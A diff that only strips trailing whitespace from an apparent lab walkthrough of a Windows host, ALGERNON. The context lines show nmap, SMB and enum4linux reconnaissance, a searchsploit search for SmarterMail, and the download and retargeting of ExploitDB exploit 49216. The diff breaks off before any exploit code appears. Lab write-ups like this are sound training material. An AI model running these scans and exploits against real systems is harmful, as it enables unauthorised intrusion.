@@ -34,7 +34,7 @@ nmap -sVC -p- -v -T4 -sT --open 192.168.239.65
 ...
 PORT      STATE SERVICE       VERSION
 21/tcp    open  ftp           Microsoft ftpd
-| ftp-syst: 
+| ftp-syst:
 |_  SYST: Windows_NT
 | ftp-anon: Anonymous FTP login allowed (FTP code 230)
 | 04-29-20  09:31PM       <DIR>          ImapRetrieval
@@ -44,7 +44,7 @@ PORT      STATE SERVICE       VERSION
 80/tcp    open  http          Microsoft IIS httpd 10.0
 |_http-server-header: Microsoft-IIS/10.0
 |_http-title: IIS Windows
-| http-methods: 
+| http-methods:
 |   Supported Methods: OPTIONS TRACE GET HEAD POST
 |_  Potentially risky methods: TRACE
 135/tcp   open  msrpc         Microsoft Windows RPC
@@ -54,7 +54,7 @@ PORT      STATE SERVICE       VERSION
 9998/tcp  open  http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
 |_http-title: Did not follow redirect to /interface/root
 |_http-favicon: Unknown favicon MD5: 9D7294CAAB5C2DF4CD916F53653714D5
-| http-methods: 
+| http-methods:
 |_  Supported Methods: GET HEAD POST OPTIONS
 | uptime-agent-info: HTTP/1.1 400 Bad Request\x0D
 | Content-Type: text/html; charset=us-ascii\x0D
@@ -138,7 +138,7 @@ session setup failed: NT_STATUS_ACCESS_DENIED
 
 nxc smb 192.168.239.65 -u '' -p '' --shares
 SMB         192.168.239.65  445    ALGERNON         [*] Windows 10 / Server 2019 Build 18362 x64 (name:ALGERNON) (domain:algernon) (signing:True) (SMBv1:None)
-SMB         192.168.239.65  445    ALGERNON         [-] algernon\: STATUS_ACCESS_DENIED 
+SMB         192.168.239.65  445    ALGERNON         [-] algernon\: STATUS_ACCESS_DENIED
 SMB         192.168.239.65  445    ALGERNON         [-] Error enumerating shares: Error occurs while reading from remote(104)
 
 enum4linux-ng -A 192.168.239.65
@@ -165,7 +165,7 @@ Browsed to `http://192.168.239.65:9998` — redirected to `http://192.168.239.65
 Searched ExploitDB for SmarterMail vulnerabilities:
 
 ```
-searchsploit smartermail  
+searchsploit smartermail
 ----------------------------------------------------------------------------------- ---------------------------------
  Exploit Title                                                                     |  Path
 ----------------------------------------------------------------------------------- ---------------------------------
@@ -190,7 +190,7 @@ Downloaded the exploit and modified the `HOST` and `LHOST` values:
 ```
 searchsploit -m 49216
 
-diff 49216.py 49216_modified.py 
+diff 49216.py 49216_modified.py
 21c21
 < HOST='192.168.1.1'
 ---
